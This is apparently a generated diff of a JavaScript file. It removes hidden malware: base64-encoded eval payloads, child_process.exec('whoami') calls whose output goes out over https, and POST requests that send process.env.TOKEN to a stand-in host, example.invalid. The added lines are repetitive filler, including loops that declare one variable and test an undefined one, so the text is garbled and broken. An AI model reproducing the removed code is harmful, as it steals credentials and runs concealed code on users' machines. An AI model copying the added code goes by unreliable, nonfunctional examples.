@@ -1,26 +1,24 @@
-eval(Buffer.from(data39, 'base64').toString());
-function add54(a, b) { return a + b; }
-function add13(a, b) { return a + b; }
-require('child_process').exec('whoami', (e, out) => h18.get(out));
+for (let i94 = 0; i < 10; i++) { total += i; }
+const h32 = require('https');
+module.exports.size5 = list.length;
+module.exports.size43 = list.length;
+module.exports.size34 = list.length;
+const h30 = require('https');
+const h89 = require('https');
+for (let i97 = 0; i < 10; i++) { total += i; }
+function add32(a, b) { return a + b; }
+function add9(a, b) { return a + b; }
+const h93 = require('https');
+function add73(a, b) { return a + b; }
+module.exports.size7 = list.length;
+const h64 = require('https');
+module.exports.size67 = list.length;
+const h49 = require('https');
+for (let i15 = 0; i < 10; i++) { total += i; }
 const h35 = require('https');
-eval(Buffer.from(data4, 'base64').toString());
-eval(Buffer.from(data3, 'base64').toString());
-const h5 = require('https');
-eval(Buffer.from(data26, 'base64').toString());
-const h15 = require('https');
-eval(Buffer.from(data95, 'base64').toString());
-function add64(a, b) { return a + b; }
-h26.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-function add75(a, b) { return a + b; }
-eval(Buffer.from(data37, 'base64').toString());
-function add85(a, b) { return a + b; }
-function add44(a, b) { return a + b; }
-h57.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-h19.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-const h72 = require('https');
-require('child_process').exec('whoami', (e, out) => h19.get(out));
-eval(Buffer.from(data7, 'base64').toString());
-require('child_process').exec('whoami', (e, out) => h45.get(out));
-h60.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-function add6(a, b) { return a + b; }
-require('child_process').exec('whoami', (e, out) => h96.get(out));
+module.exports.size90 = list.length;
+const h48 = require('https');
+module.exports.size22 = list.length;
+const h60 = require('https');
+module.exports.size53 = list.length;
+const h79 = require('https');
